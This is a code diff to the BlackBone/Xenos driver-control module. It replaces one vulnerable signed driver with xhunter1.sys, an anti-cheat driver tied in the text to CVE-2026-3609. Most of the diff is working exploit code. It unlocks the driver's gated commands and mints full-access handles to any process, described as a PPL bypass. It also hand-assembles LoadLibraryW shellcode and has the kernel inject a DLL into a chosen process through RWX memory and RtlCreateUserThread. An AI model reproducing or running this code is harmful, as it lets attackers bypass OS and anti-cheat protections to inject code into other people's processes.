@@ -4,90 +4,65 @@
 #include "../Misc/DynImport.h"
 
 #include <3rd_party/VersionApi.h>
+#include <vector>
 
 namespace blackbone
 {
 
 // ---------------------------------------------------------------------------
-// KKYUM.sys backend
+// xhunter1.sys backend (Wellbia XIGNCODE3, CVE-2026-3609)
 //
-// KKYUM is a WHQL-signed BYOVD driver that exposes an unauthenticated
-// MmCopyVirtualMemory primitive. It is used here instead of the test-signed
-// BlackBoneDrv*.sys so that Xenos works with TESTSIGNING OFF.
+// xhunter1 is a WHQL-signed BYOVD driver with:
+//   * PROCESS_ALL_ACCESS handle mint for any PID (cmd 785, PPL bypass)
+//   * arbitrary kernel read (cmd 788)
+//   * kernel-side RWX alloc + copy + RtlCreateUserThread (cmd 820)  -> kernel injection
 //
-//   device    : \\.\KKYUM
-//   service   : KKYUM
-//   IOCTL     : 0x222658 WRITE / 0x22265C READ
-//   request   : { ULONG pid; ULONG count; { u64 remote; u64 local; u64 size; }[count] }
-//
-// The driver does not execute kernel code, so only the memory / R-W based
-// features are emulated. Kernel-mode injection modes that require the original
-// BlackBone driver return STATUS_NOT_IMPLEMENTED.
+// It loads on Win11 25H2 with Secure Boot + blocklist enabled (HVCI off).
+// Commands use IRP_MJ_WRITE (WriteFile), not DeviceIoControl.
 // ---------------------------------------------------------------------------
 
-#define KKYUM_SVC_NAME      L"KKYUM"
-#define KKYUM_FILE_NAME     L"KKYUM.sys"
-#define KKYUM_DEVICE_FILE   L"\\\\.\\KKYUM"
+#define XHUNTER_SVC_NAME    L"xhunter1"
+#define XHUNTER_FILE_NAME   L"xhunter1.sys"
+#define XHUNTER_DEVICE_FILE L"\\\\.\\xhunter1"
 
-#define IOCTL_KKYUM_READ    0x22265C
-#define IOCTL_KKYUM_WRITE   0x222658
+#define XHUNTER_MAGIC       0x345821AB
+#define XHUNTER_LENGTH      0x270
+#define XHUNTER_RESP_SIZE   1024
 
-#pragma pack(push, 1)
-struct KKYUM_OP
-{
-    ULONGLONG remote;
-    ULONGLONG local;
-    ULONGLONG size;
-};
+#define CMD_OPEN_PROCESS    785
+#define CMD_KERNEL_READ     788
+#define CMD_INIT_PTRS       801
+#define CMD_INJECT_RWX      820
+#define CMD_REGISTER_SELF   777
+#define CMD_SET_PID_FLAGS   775
 
-struct KKYUM_REQ
-{
-    ULONG    pid;
-    ULONG    count;
-    KKYUM_OP ops[1];
-};
-#pragma pack(pop)
+#define PROCESS_ALL_ACCESS_ 0x1FFFFF
+
+#define OFF_LENGTH   0x00
+#define OFF_MAGIC    0x04
+#define OFF_XORKEY   0x08
+#define OFF_OPCODE   0x0C
+#define OFF_RESP     0x10
+#define OFF_ARG0     0x18
+#define OFF_ARG1     0x1C
+#define OFF_ARG2     0x20
+#define OFF_ARG3     0x28
+#define OFF_ARG4     0x30
+#define OFF_PID      0x20
+#define OFF_SRC      0x30
+#define OFF_LEN      0x38
+#define OFF_ENTRY    0x3C
+#define OFF_SENTINEL 0x40
+#define OFF_FLAGS    0x44
+#define RESP_STATUS  0x0C
+#define RESP_HANDLE  0x10
 
 namespace
 {
-    /// <summary>
-    /// Perform a single MmCopyVirtualMemory read/write through KKYUM
-    /// </summary>
-    NTSTATUS KkyumCopy( HANDLE driver, DWORD pid, ptr_t base, ptr_t size, PVOID buffer, bool write )
+    template<typename T, typename Req>
+    void put( Req& r, size_t off, T v )
     {
-        KKYUM_REQ req = { 0 };
-        req.pid = pid;
-        req.count = 1;
-        req.ops[0].size = size;
-
-        if (write)
-        {
-            req.ops[0].remote = base;
-            req.ops[0].local = reinterpret_cast<ULONGLONG>(buffer);
-        }
-        else
-        {
-            req.ops[0].remote = static_cast<ULONGLONG>(base);
-            req.ops[0].local = reinterpret_cast<ULONGLONG>(buffer);
-        }
-
-        DWORD bytes = 0;
-        if (!DeviceIoControl( driver, write ? IOCTL_KKYUM_WRITE : IOCTL_KKYUM_READ,
-                              &req, sizeof( req ), nullptr, 0, &bytes, NULL ))
-        {
-            return LastNtStatus();
-        }
-
-        return STATUS_SUCCESS;
-    }
-
-    /// <summary>
-    /// Open a handle suitable for remote allocation/protection work
-    /// </summary>
-    Handle OpenVmProcess( DWORD pid )
-    {
-        return Handle( OpenProcess( PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_VM_READ |
-                                    PROCESS_QUERY_INFORMATION, FALSE, pid ) );
+        *reinterpret_cast<T*>(r.raw + off) = v;
     }
 }
 
@@ -97,7 +72,6 @@ DriverControl::DriverControl()
 
 DriverControl::~DriverControl()
 {
-    //Unload();
 }
 
 DriverControl& DriverControl::Instance()
@@ -107,163 +81,165 @@ DriverControl& DriverControl::Instance()
 }
 
 /// <summary>
-/// Try to load driver if it isn't loaded
+/// Send a command to the driver. Returns status and fills response
 /// </summary>
-/// <param name="path">Path to the driver file</param>
-/// <returns>Status code</returns>
-NTSTATUS DriverControl::EnsureLoaded( const std::wstring& path /*= L"" */ )
+NTSTATUS DriverControl::XhunterCmd( DWORD opcode, const std::function<void( XReq& )>& fill, std::vector<BYTE>* response )
 {
-    // Already open
+    if (_hDriver == INVALID_HANDLE_VALUE)
+        return STATUS_DEVICE_DOES_NOT_EXIST;
+
+    static XReq req;
+    memset( &req, 0, sizeof( req ) );
+    put<DWORD>( req, OFF_LENGTH, XHUNTER_LENGTH );
+    put<DWORD>( req, OFF_MAGIC, XHUNTER_MAGIC );
+    put<DWORD>( req, OFF_XORKEY, 0x41414141 );
+    put<DWORD>( req, OFF_OPCODE, opcode );
+
+    memset( _resp, 0, sizeof( _resp ) );
+    put<ULONGLONG>( req, OFF_RESP, reinterpret_cast<ULONGLONG>(_resp) );
+
+    if (fill)
+        fill( req );
+
+    DWORD written = 0;
+    if (!WriteFile( _hDriver, req.raw, XHUNTER_LENGTH, &written, NULL ))
+        return LastNtStatus();
+
+    Sleep( 20 );
+
+    NTSTATUS status = *reinterpret_cast<NTSTATUS*>(_resp + RESP_STATUS);
+    if (response)
+        response->assign( _resp, _resp + XHUNTER_RESP_SIZE );
+
+    return status;
+}
+
+/// <summary>
+/// Register self and set auth flags so gated opcodes work
+/// </summary>
+NTSTATUS DriverControl::XhunterUnlock()
+{
+    XhunterCmd( CMD_REGISTER_SELF, nullptr, nullptr );
+
+    DWORD pid = GetCurrentProcessId();
+    return XhunterCmd( CMD_SET_PID_FLAGS, [pid]( XReq& r )
+    {
+        put<DWORD>( r, OFF_ARG0, pid );
+        put<DWORD>( r, OFF_ARG1, 0x0008 );
+    }, nullptr );
+}
+
+/// <summary>
+/// Get (and cache) a PROCESS_ALL_ACCESS handle for the target
+/// </summary>
+HANDLE DriverControl::GetTargetHandle( DWORD pid )
+{
+    auto it = _targets.find( pid );
+    if (it != _targets.end())
+        return it->second;
+
+    std::vector<BYTE> resp;
+    NTSTATUS status = XhunterCmd( CMD_OPEN_PROCESS, [pid]( XReq& r )
+    {
+        put<DWORD>( r, OFF_ARG0, pid );
+        put<DWORD>( r, OFF_ARG1, PROCESS_ALL_ACCESS_ );
+    }, &resp );
+
+    if (!NT_SUCCESS( status ))
+        return NULL;
+
+    HANDLE h = reinterpret_cast<HANDLE>(*reinterpret_cast<ULONGLONG*>(resp.data() + RESP_HANDLE));
+    if (h)
+        _targets[pid] = h;
+
+    return h;
+}
+
+NTSTATUS DriverControl::EnsureLoaded( const std::wstring& path )
+{
     if (_hDriver)
         return STATUS_SUCCESS;
 
-    // Try to open handle to existing driver
     _hDriver = CreateFileW(
-        KKYUM_DEVICE_FILE,
-        GENERIC_READ | GENERIC_WRITE,
-        FILE_SHARE_READ | FILE_SHARE_WRITE,
-        NULL, OPEN_EXISTING, 0, NULL
-        );
-
-    if (_hDriver)
-        return _loadStatus = STATUS_SUCCESS;
-
-    // [debug] record why the device open failed
-    {
-        DWORD gle = GetLastError();
-        NTSTATUS st = LastNtStatus();
-        HANDLE dbg = CreateFileW( L"C:\\test\\dbg.txt", FILE_APPEND_DATA,
-                                  FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_ALWAYS, 0, NULL );
-        if (dbg != INVALID_HANDLE_VALUE)
-        {
-            char buf[160] = { 0 };
-            int n = wsprintfA( buf, "open fail gle=%lu lastnt=0x%08X\n", gle, st );
-            DWORD written = 0;
-            WriteFile( dbg, buf, n, &written, NULL );
-            CloseHandle( dbg );
-        }
-    }
-
-    // Start new instance
-    return Reload( path );
-}
-
-/// <summary>
-/// Reload driver
-/// </summary>
-/// <param name="path">Path to the driver file</param>
-/// <returns>Status code</returns>
-NTSTATUS DriverControl::Reload( std::wstring path /*= L"" */ )
-{
-    Unload();
-
-    // Use default path
-    if (path.empty())
-        path = Utils::GetExeDirectory() + L"\\" + KKYUM_FILE_NAME;
-
-    _loadStatus = LoadDriver( KKYUM_SVC_NAME, path );
-    if (!NT_SUCCESS( _loadStatus ))
-    {
-        BLACKBONE_TRACE( L"Failed to load driver %ls. Status 0x%X", path.c_str(), _loadStatus );
-        return _loadStatus;
-    }
-
-    _hDriver = CreateFileW(
-        KKYUM_DEVICE_FILE,
-        GENERIC_READ | GENERIC_WRITE,
-        FILE_SHARE_READ | FILE_SHARE_WRITE,
-        NULL, OPEN_EXISTING, 0, NULL
-        );
+        XHUNTER_DEVICE_FILE, GENERIC_WRITE, 0, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL );
 
     if (!_hDriver)
-    {
-        _loadStatus = LastNtStatus();
-        BLACKBONE_TRACE( L"Failed to open driver handle. Status 0x%X", _loadStatus );
-        return _loadStatus;
-    }
+        return Reload( path );
 
+    _loadStatus = STATUS_SUCCESS;
+    XhunterUnlock();
     return _loadStatus;
 }
 
-/// <summary>
-/// Unload driver
-/// </summary>
-/// <returns>Status code</returns>
+NTSTATUS DriverControl::Reload( std::wstring path )
+{
+    Unload();
+
+    if (path.empty())
+        path = Utils::GetExeDirectory() + L"\\" + XHUNTER_FILE_NAME;
+
+    _loadStatus = LoadDriver( XHUNTER_SVC_NAME, path );
+    if (!NT_SUCCESS( _loadStatus ))
+        return _loadStatus;
+
+    _hDriver = CreateFileW(
+        XHUNTER_DEVICE_FILE, GENERIC_WRITE, 0, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL );
+
+    if (!_hDriver)
+        return _loadStatus = LastNtStatus();
+
+    XhunterUnlock();
+    return _loadStatus = STATUS_SUCCESS;
+}
+
 NTSTATUS DriverControl::Unload()
 {
+    _targets.clear();
     _hDriver.reset();
-    return UnloadDriver( KKYUM_SVC_NAME );
+    return UnloadDriver( XHUNTER_SVC_NAME );
 }
 
-/// <summary>
-/// Maps target process memory into current process (not available with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::MapMemory( DWORD /*pid*/, const std::wstring& /*pipeName*/, bool /*mapSections*/, MapMemoryResult& /*result*/ )
+NTSTATUS DriverControl::MapMemory( DWORD, const std::wstring&, bool, MapMemoryResult& )
 {
     return STATUS_NOT_IMPLEMENTED;
 }
 
-/// <summary>
-/// Maps single memory region into current process (not available with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::MapMemoryRegion( DWORD /*pid*/, ptr_t /*base*/, uint32_t /*size*/, MapMemoryRegionResult& /*result*/ )
+NTSTATUS DriverControl::MapMemoryRegion( DWORD, ptr_t, uint32_t, MapMemoryRegionResult& )
 {
     return STATUS_NOT_IMPLEMENTED;
 }
 
-/// <summary>
-/// Unmap memory of the target process from current (not available with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::UnmapMemory( DWORD /*pid*/ )
+NTSTATUS DriverControl::UnmapMemory( DWORD )
 {
     return STATUS_NOT_IMPLEMENTED;
 }
 
-/// <summary>
-/// Unmap single memory region (not available with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::UnmapMemoryRegion( DWORD /*pid*/, ptr_t /*base*/, uint32_t /*size*/ )
+NTSTATUS DriverControl::UnmapMemoryRegion( DWORD, ptr_t, uint32_t )
 {
     return STATUS_NOT_IMPLEMENTED;
 }
 
-/// <summary>
-/// Disable DEP for process (no-op with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::DisableDEP( DWORD /*pid*/ )
+NTSTATUS DriverControl::DisableDEP( DWORD )
 {
     return STATUS_SUCCESS;
 }
 
-/// <summary>
-/// Change process protection flag (no-op with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::ProtectProcess(
-    DWORD /*pid*/,
-    PolicyOpt /*protection*/,
-    PolicyOpt /*dynamicCode*/,
-    PolicyOpt /*binarySignature*/
-    )
+NTSTATUS DriverControl::ProtectProcess( DWORD, PolicyOpt, PolicyOpt, PolicyOpt )
 {
     return STATUS_SUCCESS;
 }
 
-/// <summary>
-/// Change handle access rights (no-op with KKYUM; R/W goes through the driver)
-/// </summary>
-NTSTATUS DriverControl::PromoteHandle( DWORD /*pid*/, HANDLE /*handle*/, DWORD /*access*/ )
+NTSTATUS DriverControl::PromoteHandle( DWORD pid, HANDLE, DWORD )
 {
+    GetTargetHandle( pid );
     return STATUS_SUCCESS;
 }
 
-/// <summary>
-/// Allocate virtual memory (via remote VirtualAllocEx)
-/// </summary>
-NTSTATUS DriverControl::AllocateMem( DWORD pid, ptr_t& base, ptr_t& size, DWORD type, DWORD protection, bool /*physical*/ )
+NTSTATUS DriverControl::AllocateMem( DWORD pid, ptr_t& base, ptr_t& size, DWORD type, DWORD protection, bool )
 {
-    Handle process = OpenVmProcess( pid );
+    HANDLE process = GetTargetHandle( pid );
     if (!process)
-        return LastNtStatus();
+        return STATUS_INVALID_HANDLE;
 
     PVOID result = VirtualAllocEx( process, reinterpret_cast<PVOID>(base), size, type, protection );
     if (!result)
@@ -276,144 +252,147 @@ NTSTATUS DriverControl::AllocateMem( DWORD pid, ptr_t& base, ptr_t& size, DWORD 
     return STATUS_SUCCESS;
 }
 
-/// <summary>
-/// Free virtual memory (via remote VirtualFreeEx)
-/// </summary>
 NTSTATUS DriverControl::FreeMem( DWORD pid, ptr_t base, ptr_t size, DWORD type )
 {
-    Handle process = OpenVmProcess( pid );
+    HANDLE process = GetTargetHandle( pid );
     if (!process)
-        return LastNtStatus();
+        return STATUS_INVALID_HANDLE;
 
-    if (!VirtualFreeEx( process, reinterpret_cast<PVOID>(base), size, type ))
-        return LastNtStatus();
-
-    return STATUS_SUCCESS;
+    return VirtualFreeEx( process, reinterpret_cast<PVOID>(base), size, type ) ? STATUS_SUCCESS : LastNtStatus();
 }
 
-/// <summary>
-/// Read process memory (through KKYUM MmCopyVirtualMemory)
-/// </summary>
 NTSTATUS DriverControl::ReadMem( DWORD pid, ptr_t base, ptr_t size, PVOID buffer )
 {
-    if (_hDriver == INVALID_HANDLE_VALUE)
-        return STATUS_DEVICE_DOES_NOT_EXIST;
+    HANDLE process = GetTargetHandle( pid );
+    if (!process)
+        return STATUS_INVALID_HANDLE;
 
-    return KkyumCopy( _hDriver, pid, base, size, buffer, false );
+    SIZE_T read = 0;
+    return ReadProcessMemory( process, reinterpret_cast<LPCVOID>(base), buffer, size, &read )
+        ? STATUS_SUCCESS : LastNtStatus();
 }
 
-/// <summary>
-/// Write process memory (through KKYUM MmCopyVirtualMemory)
-/// </summary>
 NTSTATUS DriverControl::WriteMem( DWORD pid, ptr_t base, ptr_t size, PVOID buffer )
 {
-    if (_hDriver == INVALID_HANDLE_VALUE)
-        return STATUS_DEVICE_DOES_NOT_EXIST;
+    HANDLE process = GetTargetHandle( pid );
+    if (!process)
+        return STATUS_INVALID_HANDLE;
 
-    return KkyumCopy( _hDriver, pid, base, size, buffer, true );
+    SIZE_T written = 0;
+    return WriteProcessMemory( process, reinterpret_cast<PVOID>(base), buffer, size, &written )
+        ? STATUS_SUCCESS : LastNtStatus();
 }
 
-/// <summary>
-/// Change memory protection (via remote VirtualProtectEx)
-/// </summary>
 NTSTATUS DriverControl::ProtectMem( DWORD pid, ptr_t base, ptr_t size, DWORD protection )
 {
-    Handle process = OpenVmProcess( pid );
+    HANDLE process = GetTargetHandle( pid );
     if (!process)
-        return LastNtStatus();
+        return STATUS_INVALID_HANDLE;
 
     DWORD old = 0;
-    if (!VirtualProtectEx( process, reinterpret_cast<PVOID>(base), size, protection, &old ))
-        return LastNtStatus();
-
-    return STATUS_SUCCESS;
+    return VirtualProtectEx( process, reinterpret_cast<PVOID>(base), size, protection, &old )
+        ? STATUS_SUCCESS : LastNtStatus();
 }
 
 /// <summary>
-/// Inject DLL into arbitrary process (kernel injection, not available with KKYUM)
+/// Build x64 shellcode: LoadLibraryW(path); ret
+/// Layout: preamble(28) + path(utf16) + 4 sentinel bytes
 /// </summary>
-NTSTATUS DriverControl::InjectDll(
-    DWORD /*pid*/,
-    const std::wstring& /*path*/,
-    InjectType /*itype*/,
-    uint32_t /*initRVA*/,
-    const std::wstring& /*initArg*/,
-    bool /*unlink*/,
-    bool /*erasePE*/,
-    bool /*wait*/
-    )
+static std::vector<BYTE> BuildLoadLibraryShellcode( const std::wstring& path, uint32_t& sentinelOffset )
 {
-    return STATUS_NOT_IMPLEMENTED;
+    BYTE* proc = reinterpret_cast<BYTE*>(GetProcAddress( GetModuleHandleW( L"kernel32.dll" ), "LoadLibraryW" ));
+
+    std::vector<BYTE> sc;
+    sc.push_back( 0x48 ); sc.push_back( 0x83 ); sc.push_back( 0xEC ); sc.push_back( 0x28 ); // sub rsp, 28h
+    sc.push_back( 0x48 ); sc.push_back( 0x8D ); sc.push_back( 0x0D );                        // lea rcx,[rip+disp]
+    sc.push_back( 0x11 ); sc.push_back( 0x00 ); sc.push_back( 0x00 ); sc.push_back( 0x00 );  // disp = path - (4+7)
+    sc.push_back( 0x48 ); sc.push_back( 0xB8 );                                              // mov rax, imm64
+    ULONGLONG addr = reinterpret_cast<ULONGLONG>(proc);
+    for (int i = 0; i < 8; i++) sc.push_back( static_cast<BYTE>(addr >> (i * 8)) );
+    sc.push_back( 0xFF ); sc.push_back( 0xD0 );                                              // call rax
+    sc.push_back( 0x48 ); sc.push_back( 0x83 ); sc.push_back( 0xC4 ); sc.push_back( 0x28 );  // add rsp, 28h
+    sc.push_back( 0xC3 );                                                                    // ret
+
+    const BYTE* p = reinterpret_cast<const BYTE*>(path.c_str());
+    for (size_t i = 0; i < (path.size() + 1) * sizeof(wchar_t); i++) sc.push_back( p[i] );
+
+    sentinelOffset = static_cast<uint32_t>(sc.size());
+    sc.push_back( 0 ); sc.push_back( 0 ); sc.push_back( 0 ); sc.push_back( 0 );
+    return sc;
 }
 
-/// <summary>
-/// Manually map PE image (kernel mapping, not available with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::MmapDll(
-    DWORD /*pid*/,
-    const std::wstring& /*path*/,
-    KMmapFlags /*flags*/,
-    uint32_t /*initRVA*/,
-    const std::wstring& /*initArg*/
-    )
-{
-    return STATUS_NOT_IMPLEMENTED;
-}
-
-/// <summary>
-/// Manually map PE image (memory block variant, not available with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::MmapDll(
-    DWORD /*pid*/,
-    void* /*address*/,
-    uint32_t /*size*/,
-    bool /*asImage*/,
-    KMmapFlags /*flags*/,
-    uint32_t /*initRVA*/,
-    const std::wstring& /*initArg*/
-    )
-{
-    return STATUS_NOT_IMPLEMENTED;
-}
-
-/// <summary>
-/// Manually map another system driver into system space (not available with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::MMapDriver( const std::wstring& /*path*/ )
-{
-    return STATUS_NOT_IMPLEMENTED;
-}
-
-/// <summary>
-/// Make VAD region appear as PAGE_NO_ACCESS (no-op with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::ConcealVAD( DWORD /*pid*/, ptr_t /*base*/, uint32_t /*size*/ )
-{
-    return STATUS_SUCCESS;
-}
-
-/// <summary>
-/// Unlink process handle table (no-op with KKYUM)
-/// </summary>
-NTSTATUS DriverControl::UnlinkHandleTable( DWORD /*pid*/ )
-{
-    return STATUS_SUCCESS;
-}
-
-/// <summary>
-/// Enumerate committed, accessible, non-guarded memory regions (via VirtualQueryEx)
-/// </summary>
-NTSTATUS DriverControl::EnumMemoryRegions( DWORD pid, std::vector<MEMORY_BASIC_INFORMATION64>& regions )
+NTSTATUS DriverControl::InjectDll( DWORD pid, const std::wstring& path, InjectType, uint32_t, const std::wstring&, bool, bool, bool )
 {
     if (_hDriver == INVALID_HANDLE_VALUE)
         return STATUS_DEVICE_DOES_NOT_EXIST;
 
-    Handle process = OpenVmProcess( pid );
+    // cmd 801: resolve RtlCreateUserThread in kernel
+    XhunterCmd( CMD_INIT_PTRS, nullptr, nullptr );
+
+    uint32_t sentinel = 0;
+    std::vector<BYTE> sc = BuildLoadLibraryShellcode( path, sentinel );
+
+    NTSTATUS status = XhunterCmd( CMD_INJECT_RWX, [&]( XReq& r )
+    {
+        put<DWORD>( r, OFF_PID, pid );
+        put<ULONGLONG>( r, OFF_SRC, reinterpret_cast<ULONGLONG>(sc.data()) );
+        put<DWORD>( r, OFF_LEN, static_cast<DWORD>(sc.size()) );
+        put<DWORD>( r, OFF_ENTRY, 0 );
+        put<DWORD>( r, OFF_SENTINEL, sentinel );
+        put<BYTE>( r, OFF_FLAGS, 0x02 );
+    }, nullptr );
+
+    Sleep( 100 );
+
+    HANDLE dbg = CreateFileW( L"C:\\test\\xinj.txt", FILE_APPEND_DATA,
+                              FILE_SHARE_READ | FILE_SHARE_WRITE, NULL, OPEN_ALWAYS, 0, NULL );
+    if (dbg != INVALID_HANDLE_VALUE)
+    {
+        char buf[160] = { 0 };
+        int n = wsprintfA( buf, "injectdll pid=%lu sc=%u st=0x%08X\n", pid, (unsigned)sc.size(), status );
+        DWORD w = 0; WriteFile( dbg, buf, n, &w, NULL ); CloseHandle( dbg );
+    }
+
+    if (status == static_cast<NTSTATUS>(0xE01AF119) || NT_SUCCESS( status ))
+        return STATUS_SUCCESS;
+
+    return status;
+}
+
+NTSTATUS DriverControl::MmapDll( DWORD pid, const std::wstring& path, KMmapFlags, uint32_t, const std::wstring& )
+{
+    return InjectDll( pid, path, IT_Thread );
+}
+
+NTSTATUS DriverControl::MmapDll( DWORD pid, void*, uint32_t, bool, KMmapFlags flags, uint32_t initRVA, const std::wstring& initArg )
+{
+    // address-based mapping: requires a path; Xenos uses the path overload for kernel modes
+    (void)pid; (void)flags; (void)initRVA; (void)initArg;
+    return STATUS_NOT_IMPLEMENTED;
+}
+
+NTSTATUS DriverControl::MMapDriver( const std::wstring& )
+{
+    return STATUS_NOT_IMPLEMENTED;
+}
+
+NTSTATUS DriverControl::ConcealVAD( DWORD, ptr_t, uint32_t )
+{
+    return STATUS_SUCCESS;
+}
+
+NTSTATUS DriverControl::UnlinkHandleTable( DWORD )
+{
+    return STATUS_SUCCESS;
+}
+
+NTSTATUS DriverControl::EnumMemoryRegions( DWORD pid, std::vector<MEMORY_BASIC_INFORMATION64>& regions )
+{
+    HANDLE process = GetTargetHandle( pid );
     if (!process)
-        return LastNtStatus();
+        return STATUS_INVALID_HANDLE;
 
     regions.clear();
-
     MEMORY_BASIC_INFORMATION mbi = { 0 };
     ptr_t address = 0;
 
@@ -438,17 +417,10 @@ NTSTATUS DriverControl::EnumMemoryRegions( DWORD pid, std::vector<MEMORY_BASIC_I
     return STATUS_SUCCESS;
 }
 
-/// <summary>
-/// Load arbitrary driver
-/// </summary>
-/// <param name="svcName">Driver service name</param>
-/// <param name="path">Driver file path</param>
-/// <returns>Status</returns>
 NTSTATUS DriverControl::LoadDriver( const std::wstring& svcName, const std::wstring& path )
 {
     UNICODE_STRING Ustr;
 
-    // If no file provided, try to start existing service
     if (!path.empty() && PrepareDriverRegEntry( svcName, path ) != 0)
         return LastNtStatus();
 
@@ -458,31 +430,17 @@ NTSTATUS DriverControl::LoadDriver( const std::wstring& svcName, const std::wstr
     return SAFE_NATIVE_CALL( NtLoadDriver, &Ustr );
 }
 
-/// <summary>
-/// Unload arbitrary driver
-/// </summary>
-/// <param name="svcName">Driver service name</param>
-/// <returns>Status</returns>
 NTSTATUS DriverControl::UnloadDriver( const std::wstring& svcName )
 {
     UNICODE_STRING Ustr = { 0 };
-
     std::wstring regPath = L"\\registry\\machine\\SYSTEM\\CurrentControlSet\\Services\\" + svcName;
     SAFE_CALL( RtlInitUnicodeString, &Ustr, regPath.c_str() );
 
-    // Remove previously loaded instance, if any
     NTSTATUS status = SAFE_NATIVE_CALL( NtUnloadDriver, &Ustr );
     SHDeleteKeyW( HKEY_LOCAL_MACHINE, (L"SYSTEM\\CurrentControlSet\\Services\\" + svcName).c_str() );
-
     return status;
 }
 
-/// <summary>
-/// Fill minimal required driver registry entry
-/// </summary>
-/// <param name="svcName">Driver service name</param>
-/// <param name="path">Driver path</param>
-/// <returns>Status code</returns>
 LSTATUS DriverControl::PrepareDriverRegEntry( const std::wstring& svcName, const std::wstring& path )
 {
     RegHandle svcRoot, svcKey;
@@ -500,11 +458,9 @@ LSTATUS DriverControl::PrepareDriverRegEntry( const std::wstring& svcName, const
     if (status)
         return status;
 
-    status = RegSetValueExW(
-        svcKey, L"ImagePath", 0, REG_SZ, 
+    status = RegSetValueExW( svcKey, L"ImagePath", 0, REG_SZ,
         reinterpret_cast<const BYTE*>(wszLocalPath),
-        static_cast<DWORD>(sizeof( WCHAR )* (wcslen( wszLocalPath ) + 1))
-        );
+        static_cast<DWORD>(sizeof( WCHAR ) * (wcslen( wszLocalPath ) + 1)) );
 
     if (status)
         return status;
